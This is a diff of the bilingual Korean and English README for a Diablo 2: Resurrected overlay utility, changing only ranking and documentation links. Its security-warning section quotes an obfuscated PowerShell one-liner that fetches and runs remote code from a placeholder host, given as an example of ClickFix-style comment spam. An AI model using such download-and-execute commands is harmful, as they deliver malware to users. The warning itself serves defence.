@@ -3,7 +3,7 @@
 <a name="korean"></a>
 # 🛡️ 디아블로 2: 레저렉션 다기능 유틸리티 오버레이 - DUO
 
-[![Live Ranking](https://img.shields.io/badge/Live%20Ranking-rank.d2rduo.com-D4AF37.svg)](https://rank.d2rduo.com)
+[![Live Ranking](https://img.shields.io/badge/Live%20Ranking-d2rduo.com-D4AF37.svg)](https://d2rduo.com)
 [![Platform](https://img.shields.io/badge/Platform-Windows%2011%20%7C%2010%20%2864--bit%29-0078D6.svg?logo=windows)](#compatibility-kr)
 [![VirusTotal](https://img.shields.io/badge/VirusTotal-Safe%20%26%20Clean-005BBB?logo=virustotal)](https://www.virustotal.com/gui/url/95051fedab25f74e85209b25f67705539a1cf935f1387c62e1dad56033eb40f5)
 [![License](https://img.shields.io/badge/Type-Freeware%20%28CC%20BY--NC--ND%204.0%29-green.svg)](https://creativecommons.org/licenses/by-nc-nd/4.0/)
@@ -14,8 +14,8 @@
 **실시간 파밍 랭킹 & 사냥터 메타**를 비롯해 **공포의 영역·우버디아 추적**, **실시간 아이템 사전·Shift 비교**, **맞춤형 버프 타이머**, **파밍 리포트 & 런 플래너**까지 사냥에 필요한 핵심 편의 기능을 게임 화면 위에 직관적으로 제공합니다.
 
 > **🚀 주요 바로가기**
-> * **🏆 실시간 파밍 랭킹 & 사냥터 메타:** [rank.d2rduo.com 바로가기](https://rank.d2rduo.com) — 실시간 순위, 최근 득템 피드, 사냥터 효율 분석
-> * **📥 최신 버전 설치 파일:** [DUO_Setup.exe 다운로드](https://github.com/ggeonu-abi/D2RUO/releases/latest/download/DUO_Setup.exe) · [공식 문서 웹페이지](https://d2rduo.com/)
+> * **🏆 실시간 파밍 랭킹 & 사냥터 메타:** [d2rduo.com 바로가기](https://d2rduo.com) — 실시간 순위, 최근 득템 피드, 사냥터 효율 분석
+> * **📥 최신 버전 설치 파일:** [DUO_Setup.exe 다운로드](https://github.com/ggeonu-abi/D2RUO/releases/latest/download/DUO_Setup.exe) · [공식 문서 웹페이지](https://docs.d2rduo.com/)
 
 > **⚠️ 사용 주의 및 안내**
 >
@@ -25,7 +25,7 @@
 
 > **🚨 보안 주의 — 이슈 댓글 악성 명령어(스팸) 사칭 주의**
 >
-> * **공식 해결책은 항상 GitHub 이슈 본문(저장소 관리자 공식 안내), 릴리스 노트, [공식 문서 사이트](https://d2rduo.com/)에만 게시됩니다.** DUO 개발자는 문제 해결을 위해 댓글의 PowerShell/CMD/터미널 원라이너(한 줄 명령어) 실행을 요구하지 않습니다.
+> * **공식 해결책은 항상 GitHub 이슈 본문(저장소 관리자 공식 안내), 릴리스 노트, [공식 문서 사이트](https://docs.d2rduo.com/)에만 게시됩니다.** DUO 개발자는 문제 해결을 위해 댓글의 PowerShell/CMD/터미널 원라이너(한 줄 명령어) 실행을 요구하지 않습니다.
 > * 최근 GitHub 이슈 댓글에 *"나도 같은 문제를 겪었는데 캐시 초기화로 해결했다 · Win+X로 PowerShell을 열어 아래 명령어를 붙여넣으세요"* 처럼 정상 해결 팁으로 위장해 악성코드를 실행시키는 **ClickFix 계열 스팸**이 발생하고 있습니다.
 > * **실제 악성 유도 사례 (절대 실행 금지):**
 >   * 난독화 문자열 결합 + 원격 실행: `iex (irm ("malicious{0}.invalid" -f "..."))`
@@ -212,7 +212,7 @@ DUO는 **Windows 11 (64-bit)** 환경에 최적화되어 있습니다. 화면 �
 
 ### <a id="feature-ranking-kr"></a>1. 🏆 실시간 파밍 랭킹 & 웹 대시보드
 
-**[🏆 실시간 파밍 랭킹 웹 대시보드 바로가기 — rank.d2rduo.com](https://rank.d2rduo.com)**
+**[🏆 실시간 파밍 랭킹 웹 대시보드 바로가기 — d2rduo.com](https://d2rduo.com)**
 
 인게임 파밍 활동(런 수, 사냥 시간, 전령, 득템)을 익명으로 집계해 게임 내 미니 HUD와 웹 대시보드에서 실시간 순위 및 사냥터 메타를 확인하는 주력 기능입니다.
 
@@ -455,7 +455,7 @@ Windows 11 클린 설치 직후에도 구버전 번들이 탑재되어 있거나
 <a name="english"></a>
 # 🛡️ Diablo 2: Resurrected Utility Overlay - DUO
 
-[![Live Ranking](https://img.shields.io/badge/Live%20Ranking-rank.d2rduo.com-D4AF37.svg)](https://rank.d2rduo.com)
+[![Live Ranking](https://img.shields.io/badge/Live%20Ranking-d2rduo.com-D4AF37.svg)](https://d2rduo.com)
 [![Platform](https://img.shields.io/badge/Platform-Windows%2011%20%7C%2010%20%2864--bit%29-0078D6.svg?logo=windows)](#compatibility-en)
 [![VirusTotal](https://img.shields.io/badge/VirusTotal-Safe%20%26%20Clean-005BBB?logo=virustotal)](https://www.virustotal.com/gui/url/95051fedab25f74e85209b25f67705539a1cf935f1387c62e1dad56033eb40f5)
 [![License](https://img.shields.io/badge/Type-Freeware%20%28CC%20BY--NC--ND%204.0%29-green.svg)](https://creativecommons.org/licenses/by-nc-nd/4.0/)
@@ -468,8 +468,8 @@ A **multi-purpose utility overlay (DUO)** designed to make Diablo 2: Resurrected
 From **Live Farming Rankings & Area Meta** to **Terror Zone / DClone tracking**, **In-Game Item Search & Shift Comparison**, **Custom Buff Timers**, and **Farming Reports & Run Planning**, DUO delivers essential quality-of-life tools directly over your game screen.
 
 > **🚀 Quick Links**
-> * **🏆 Live Farming Ranking & Area Meta:** [Visit rank.d2rduo.com](https://rank.d2rduo.com) — Live community standings, recent drop feed, and farming efficiency meta
-> * **📥 Latest Installer:** [Download DUO_Setup.exe](https://github.com/ggeonu-abi/D2RUO/releases/latest/download/DUO_Setup.exe) · [Official Documentation](https://d2rduo.com/en/)
+> * **🏆 Live Farming Ranking & Area Meta:** [Visit d2rduo.com](https://d2rduo.com) — Live community standings, recent drop feed, and farming efficiency meta
+> * **📥 Latest Installer:** [Download DUO_Setup.exe](https://github.com/ggeonu-abi/D2RUO/releases/latest/download/DUO_Setup.exe) · [Official Documentation](https://docs.d2rduo.com/en/)
 
 > **⚠️ Disclaimer**
 >
@@ -479,7 +479,7 @@ From **Live Farming Rankings & Area Meta** to **Terror Zone / DClone tracking**,
 
 > **🚨 Security Warning — Watch Out for Malicious Issue-Comment Scams**
 >
-> * **Official fixes and troubleshooting guides are published exclusively in the GitHub issue body (official maintainer notices), Release Notes, and the [Official Documentation](https://d2rduo.com/en/).** DUO maintainers will never ask you to run a PowerShell, CMD, or terminal one-liner posted in comments.
+> * **Official fixes and troubleshooting guides are published exclusively in the GitHub issue body (official maintainer notices), Release Notes, and the [Official Documentation](https://docs.d2rduo.com/en/).** DUO maintainers will never ask you to run a PowerShell, CMD, or terminal one-liner posted in comments.
 > * Automated **ClickFix-style spam comments** have targeted GitHub issues by pretending to offer a quick fix (e.g., *"I hit the exact same issue — clearing the cached state fixed it. Open PowerShell via Win+X and paste this:"*) to trick users into executing remote malware.
 > * **Common Malicious Examples (NEVER run these):**
 >   * Obfuscated string-formatted remote execution: `iex (irm ("malicious{0}.invalid" -f "..."))`
@@ -666,7 +666,7 @@ Item OCR hotkeys can be rebound at the bottom of the Item Search window, and Buf
 
 ### <a id="feature-ranking-en"></a>1. 🏆 Live Farming Ranking & Web Dashboard
 
-**[🏆 Open Live Farming Ranking Web Dashboard — rank.d2rduo.com](https://rank.d2rduo.com)**
+**[🏆 Open Live Farming Ranking Web Dashboard — d2rduo.com](https://d2rduo.com)**
 
 Anonymously aggregates your in-game farming activity (runs, hunting time, Heralds, and drops) so you can view live community standings and area metas from an in-game mini HUD or the web dashboard.
 
